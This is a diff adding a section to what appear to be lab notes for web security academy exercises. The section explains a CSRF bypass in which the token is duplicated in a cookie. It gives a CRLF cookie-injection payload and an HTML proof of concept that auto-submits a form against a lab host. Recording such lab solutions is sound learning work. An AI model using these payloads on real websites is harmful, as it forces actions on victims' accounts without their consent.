@@ -456,6 +456,24 @@ Referrer-Policy: unsafe-url
 
 ---
 
+### CSRF where token is duplicated in cookie
+
+**Methodology:** The server only checks that the `csrf` body param matches the `csrf` cookie, not that it's a real token. The search function reflects input into `Set-Cookie` (CRLF injection), so inject a known `csrf` cookie into the victim, then submit the form with the same value.
+
+**Payload(s):**
+
+CRLF cookie injection via search:
+```
+/?search=test%0d%0aSet-Cookie:%20csrf=fake%3b%20SameSite=None
+```
+
+In the PoC: set the form's `csrf=fake` and inject the cookie before submitting:
+```
+<img src="https://YOUR-LAB-ID.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrf=fake%3b%20SameSite=None" onerror="document.forms[0].submit();"/>
+```
+
+---
+
 ## OAuth authentication
 
 ### OAuth account hijacking via redirect_uri
